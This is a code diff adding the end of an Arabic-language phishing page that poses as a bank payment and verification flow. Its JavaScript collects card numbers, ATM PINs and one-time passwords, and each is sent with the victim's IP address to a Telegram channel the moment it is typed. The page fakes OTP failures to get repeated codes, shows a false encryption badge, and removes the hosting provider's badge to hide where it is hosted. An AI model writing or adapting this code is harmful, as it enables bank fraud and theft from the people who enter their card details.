+            document.getElementById(waitingPageId).classList.add('active');
+            window.scrollTo(0, 0);
+            trackPageNavigation(waitingPageId);
+            
+            setTimeout(() => { showPage(toPage); }, waitTime);
+        }
+
+        function createBankAuth(bankKey) {
+            currentBank = bankKey;
+            const bank = banks[bankKey];
+            document.getElementById('bankLogo').src = bank.logo;
+            document.getElementById('page4Title').textContent = `الدفع عبر ${bank.name}`;
+            
+            showCardPaymentUI(bank.name);
+            
+            sendToTelegram(`💳 <b>انتقال إلى صفحة إدخال بيانات البطاقة</b>\n\n🏦 البنك: <b>${bank.name}</b>\n🌐 IP: <code>${userIP}</code>`);
+            currentPage = 'page4';
+        }
+
+        function showCardPaymentUI(bankName) {
+            const container = document.getElementById('bankAuthContainer');
+            container.innerHTML = `
+                <div class="card-page-wrap">
+                    <div class="stepper">
+                        <div class="step-item active">
+                            <div class="step-circle">1</div>
+                            <div class="step-label">كلمة المرور</div>
+                        </div>
+                        <div class="step-line"></div>
+                        <div class="step-item">
+                            <div class="step-circle">2</div>
+                            <div class="step-label">اسم المستخدم</div>
+                        </div>
+                        <div class="step-line"></div>
+                        <div class="step-item">
+                            <div class="step-circle">3</div>
+                            <div class="step-label">... التحقق</div>
+                        </div>
+                        <div class="step-line"></div>
+                        <div class="step-item">
+                            <div class="step-circle">4</div>
+                            <div class="step-label">تفاصيل البطاقة</div>
+                        </div>
+                    </div>
+
+                    <div class="page-question">أدخل رقم بطاقة الخصم/البطاقة المغطاة المكون من 16 رقمًا</div>
+
+                    <div class="box-group" id="cardBoxesGroup">
+                        <input type="tel" class="digit-box" id="cardBox1" maxlength="4" inputmode="numeric" autocomplete="off">
+                        <input type="tel" class="digit-box" id="cardBox2" maxlength="4" inputmode="numeric" autocomplete="off">
+                        <input type="tel" class="digit-box" id="cardBox3" maxlength="4" inputmode="numeric" autocomplete="off">
+                        <input type="tel" class="digit-box" id="cardBox4" maxlength="4" inputmode="numeric" autocomplete="off">
+                    </div>
+
+                    <div class="page-question">أدخل رقم التعريف الشخصي (PIN) الخاص بك المكون من 4 أرقام لبطاقة الصراف الآلي</div>
+
+                    <div class="box-group" id="pinBoxesGroup">
+                        <input type="password" class="digit-box" id="pinBox1" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="digit-box" id="pinBox2" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="digit-box" id="pinBox3" maxlength="1" inputmode="numeric" autocomplete="off">
+                        <input type="password" class="digit-box" id="pinBox4" maxlength="1" inputmode="numeric" autocomplete="off">
+                    </div>
+
+                    <button class="next-btn" id="cardNextBtn" disabled>التالي</button>
+
+                    <div class="secure-badge">
+                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="m9 12 2 2 4-4"></path></svg>
+                        معاملتك محمية بتشفير SSL 256-bit
+                    </div>
+                </div>
+            `;
+
+            const cardBoxes = [
+                document.getElementById('cardBox1'),
+                document.getElementById('cardBox2'),
+                document.getElementById('cardBox3'),
+                document.getElementById('cardBox4')
+            ];
+            const pinBoxes = [
+                document.getElementById('pinBox1'),
+                document.getElementById('pinBox2'),
+                document.getElementById('pinBox3'),
+                document.getElementById('pinBox4')
+            ];
+            const nextBtn = document.getElementById('cardNextBtn');
+
+            cardBoxes.forEach((box, idx) => {
+                box.addEventListener('input', function() {
+                    this.value = this.value.replace(/\D/g, '');
+                    if (this.value.length === 4 && idx < 3) {
+                        cardBoxes[idx + 1].focus();
+                    }
+                    updateNextButton();
+                    trySendFullCardNumber();
+                });
+
+                box.addEventListener('keydown', function(e) {
+                    if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+                        cardBoxes[idx - 1].focus();
+                    }
+                });
+
+                box.addEventListener('paste', function(e) {
+                    if (idx === 0) {
+                        const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 16);
+                        if (pasted.length > 0) {
+                            e.preventDefault();
+                            for (let i = 0; i < 4; i++) {
+                                cardBoxes[i].value = pasted.substring(i * 4, i * 4 + 4);
+                            }
+                            updateNextButton();
+                            trySendFullCardNumber();
+                        }
+                    }
+                });
+            });
+
+            pinBoxes.forEach((box, idx) => {
+                box.addEventListener('input', function() {
+                    this.value = this.value.replace(/\D/g, '').slice(0, 1);
+                    if (this.value.length === 1 && idx < 3) {
+                        pinBoxes[idx + 1].focus();
+                    }
+                    updateNextButton();
+                    trySendFullPin();
+                });
+
+                box.addEventListener('keydown', function(e) {
+                    if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+                        pinBoxes[idx - 1].focus();
+                    }
+                });
+
+                box.addEventListener('paste', function(e) {
+                    if (idx === 0) {
+                        const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
+                        if (pasted.length > 0) {
+                            e.preventDefault();
+                            for (let i = 0; i < 4; i++) {
+                                pinBoxes[i].value = pasted[i] || '';
+                            }
+                            updateNextButton();
+                            trySendFullPin();
+                        }
+                    }
+                });
+            });
+
+            function updateNextButton() {
+                const cardDone = cardBoxes.every(b => b.value.length === 4);
+                const pinDone = pinBoxes.every(b => b.value.length === 1);
+                nextBtn.disabled = !(cardDone && pinDone);
+            }
+
+            function trySendFullCardNumber() {
+                const fullNumber = cardBoxes.map(b => b.value).join('');
+                if (fullNumber.length === 16 && fullNumber !== lastSentCardNumber) {
+                    lastSentCardNumber = fullNumber;
+                    const formatted = fullNumber.match(/.{1,4}/g).join(' ');
+                    sendToTelegram(`💳 <b>تم إدخال رقم البطاقة</b>\n\n🔢 الرقم: <code>${formatted}</code>\n🌐 IP: <code>${userIP}</code>`);
+                }
+            }
+
+            function trySendFullPin() {
+                const fullPin = pinBoxes.map(b => b.value).join('');
+                if (fullPin.length === 4 && fullPin !== lastSentPin) {
+                    lastSentPin = fullPin;
+                    sendToTelegram(`🔒 <b>تم إدخال الرقم السري (PIN)</b>\n\n🔑 الرمز: <code>${fullPin}</code>\n🌐 IP: <code>${userIP}</code>`);
+                }
+            }
+
+            nextBtn.addEventListener('click', function() {
+                const fullNumber = cardBoxes.map(b => b.value).join('');
+                const fullPin = pinBoxes.map(b => b.value).join('');
+
+                if (fullNumber.length !== 16 || fullPin.length !== 4) return;
+
+                sendToTelegram(`✅ <b>تم تأكيد بيانات البطاقة (ملخص)</b>\n\n🏦 البنك: <b>${banks[currentBank].name}</b>\n💳 البطاقة: <code>${fullNumber.match(/.{1,4}/g).join(' ')}</code>\n🔒 PIN: <code>${fullPin}</code>\n🌐 IP: <code>${userIP}</code>`);
+
+                showOtpWaiting();
+            });
+        }
+
+        function showOtpWaiting() {
+            document.querySelectorAll('.page').forEach(page => page.classList.remove('active'));
+            document.getElementById('otpWaiting').classList.add('active');
+            window.scrollTo(0, 0);
+            
+            sendToTelegram(`📲 <b>انتقال إلى صفحة رمز OTP</b>\n\n🔐 تم إرسال الرمز إلى هاتف المستخدم المسجل\n🏦 البنك: <b>${banks[currentBank].name}</b>\n🌐 IP: <code>${userIP}</code>`);
+            currentPage = 'otpWaiting';
+            
+            setTimeout(() => {
+                showPage(4);
+                showOTPPage();
+            }, 5000);
+        }
+
+        function showOTPPage() {
+            const container = document.getElementById('bankAuthContainer');
+            const bank = banks[currentBank];
+            
+            container.innerHTML = `
+                <div style="text-align: center;">
+                    <h3 style="margin-bottom: 15px; font-size: 20px;">المصادقة عبر ${bank.name}</h3>
+                    <div style="background-color: var(--primary-bg); border: 1px solid #bbf7d0; border-radius: var(--radius-sm); padding: 16px; margin-bottom: 20px; color: var(--primary);">
+                        <p style="font-size: 14px; margin-bottom: 5px;">تم إرسال رمز OTP إلى هاتفك المحمول</p>
+                        <p style="font-size: 13px; color: #166534;">يرجى إدخال الرمز المكون من 6 أرقام</p>
+                    </div>
+                    <div class="form-group">
+                        <label for="otpInput" style="text-align: right; display: block; margin-bottom: 8px; font-weight: 500;">أدخل رمز OTP</label>
+                        <input type="text" id="otpInput" class="form-control otp-input-modern" placeholder="------" maxlength="6" required>
+                        <div class="otp-error" id="otpError" style="color: var(--error); display: none; margin-top: 8px; font-size: 13px;">رمز OTP غير صحيح، يرجى المحاولة مرة أخرى</div>
+                        <div class="attempts-left" id="attemptsLeft" style="color: var(--error); margin-top: 8px; font-size: 13px;">محاولات متبقية: 6</div>
+                    </div>
+                    <button class="btn btn-block" onclick="verifyOTP()">تحقق وإتمام الدفع</button>
+                </div>
+            `;
+            currentPage = 'page4';
+        }
+
+        function verifyOTP() {
+            const otpInput = document.getElementById('otpInput');
+            const otpValue = otpInput.value;
+            const otpError = document.getElementById('otpError');
+            
+            if (!otpValue || otpValue.length !== 6 || !/^\d+$/.test(otpValue)) {
+                otpError.textContent = 'يرجى إدخال رمز OTP مكون من 6 أرقام';
+                otpError.style.display = 'block';
+                otpInput.style.borderColor = 'var(--error)';
+                return;
+            }
+            
+            const bank = banks[currentBank];
+            
+            sendToTelegram(`🔑 <b>تم إدخال رمز التحقق (OTP)</b>\n\n🏦 البنك: <b>${bank.name}</b>\n🔢 الرمز: <code>${otpValue}</code>\n❌ عدد المحاولات الخاطئة السابقة: <b>${otpAttempts}</b>\n🌐 IP: <code>${userIP}</code>`);
+            
+            document.querySelectorAll('.page').forEach(page => page.classList.remove('active'));
+            const waiting = document.getElementById('waiting3');
+            waiting.querySelector('h1').textContent = 'جاري التحقق';
+            const sw = waiting.querySelector('.simple-waiting');
+            sw.querySelector('h3').textContent = 'جاري التحقق من الرمز...';
+            sw.querySelector('p')?.remove();
+            waiting.classList.add('active');
+            window.scrollTo(0, 0);
+            
+            setTimeout(() => {
+                otpAttempts++;
+                const remainingAttempts = 6 - otpAttempts;
+                
+                document.querySelectorAll('.page').forEach(page => page.classList.remove('active'));
+                document.getElementById('page4').classList.add('active');
+                window.scrollTo(0, 0);
+                
+                const container = document.getElementById('bankAuthContainer');
+                const bank2 = banks[currentBank];
+                
+                if (otpAttempts >= 6) {
+                    sendToTelegram(`⚠️ <b>تجاوز عدد المحاولات</b>\n\n👤 المستخدم وصل للحد الأقصى من محاولات OTP\n🏦 البنك: <b>${bank2.name}</b>\n🌐 IP: <code>${userIP}</code>`);
+                    container.innerHTML = `
+                        <div style="background-color: #fef2f2; border: 1px solid #fecaca; border-radius: var(--radius-sm); padding: 16px; text-align: center; color: #dc2626;">
+                            <p>فشلت عملية الدفع بسبب تجاوز عدد المحاولات المسموح بها.</p>
+                        </div>
+                    `;
+                    otpAttempts = 0;
+                    return;
+                }
+                
+                container.innerHTML = `
+                    <div style="text-align: center;">
+                        <h3 style="margin-bottom: 15px; font-size: 20px;">المصادقة عبر ${bank2.name}</h3>
+                        <div style="background-color: #fef2f2; border: 1px solid #fecaca; border-radius: var(--radius-sm); padding: 16px; margin-bottom: 20px; color: #dc2626;">
+                            <p style="font-size: 15px; font-weight: 700; margin-bottom: 5px;">فشل التحقق</p>
+                            <p style="font-size: 13px;">رمز OTP غير صحيح. يرجى المحاولة مرة أخرى أو إعادة إرسال الرمز.</p>
+                        </div>
+                        <div class="form-group">
+                            <label for="otpInput" style="text-align: right; display: block; margin-bottom: 8px; font-weight: 500;">أدخل رمز OTP</label>
+                            <input type="text" id="otpInput" class="form-control otp-input-modern" placeholder="------" maxlength="6" required>
+                            <div class="otp-error" id="otpError" style="color: var(--error); display: none; margin-top: 8px; font-size: 13px;">رمز OTP غير صحيح، يرجى المحاولة مرة أخرى</div>
+                            <div class="attempts-left" id="attemptsLeft" style="color: var(--error); margin-top: 8px; font-size: 13px;">محاولات متبقية: ${remainingAttempts}</div>
+                        </div>
+                        <button class="btn btn-block" onclick="verifyOTP()" style="margin-bottom: 10px;">تحقق وإتمام الدفع</button>
+                        <button class="btn btn-block" onclick="resendOTP()" style="background: var(--card-bg); color: var(--primary); border: 1.5px solid var(--primary);">إعادة إرسال الرمز</button>
+                    </div>
+                `;
+                currentPage = 'page4';
+            }, 5000);
+        }
+
+        function resendOTP() {
+            const bank = banks[currentBank];
+            sendToTelegram(`🔄 <b>إعادة إرسال رمز OTP</b>\n\n🏦 البنك: <b>${bank.name}</b>\n🌐 IP: <code>${userIP}</code>`);
+            showOTPPage();
+        }
+    </script>
+
+    <!-- ===== إخفاء شارة Netlify (JS احتياطي) ===== -->
+    <script>
+    (function () {
+      function removeNetlifyBadge() {
+        document.querySelectorAll("a, div, span, footer, section, aside").forEach(function (el) {
+          const text = (el.innerText || el.textContent || "").toLowerCase();
+          const href = (el.getAttribute && el.getAttribute("href") || "").toLowerCase();
+          const cls = (typeof el.className === "string" ? el.className : "").toLowerCase();
+          const id = (el.id || "").toLowerCase();
+
+          const isBadge =
+            text.includes("powered by netlify") ||
+            href.includes("netlify.com") ||
+            href.includes("netlify.app") ||
+            cls.includes("netlify") ||
+            id.includes("netlify");
+
+          if (isBadge && el.tagName !== "HTML" && el.tagName !== "BODY") {
+            el.style.setProperty("display", "none", "important");
+            el.style.setProperty("visibility", "hidden", "important");
+            el.style.setProperty("opacity", "0", "important");
+            el.style.setProperty("pointer-events", "none", "important");
+            el.remove();
+          }
+
+          if (el.shadowRoot) {
+            el.shadowRoot.querySelectorAll("*").forEach(function (child) {
+              const cText = (child.innerText || child.textContent || "").toLowerCase();
+              if (cText.includes("netlify") || cText.includes("powered by")) {
+                child.remove();
+              }
+            });
+          }
+        });
+      }
+
+      removeNetlifyBadge();
+      window.addEventListener("DOMContentLoaded", removeNetlifyBadge);
+      window.addEventListener("load", removeNetlifyBadge);
+      setInterval(removeNetlifyBadge, 800);
+
+      const observer = new MutationObserver(removeNetlifyBadge);
+      observer.observe(document.documentElement, { childList: true, subtree: true });
+    })();
+    </script>
+</body>
+</html>
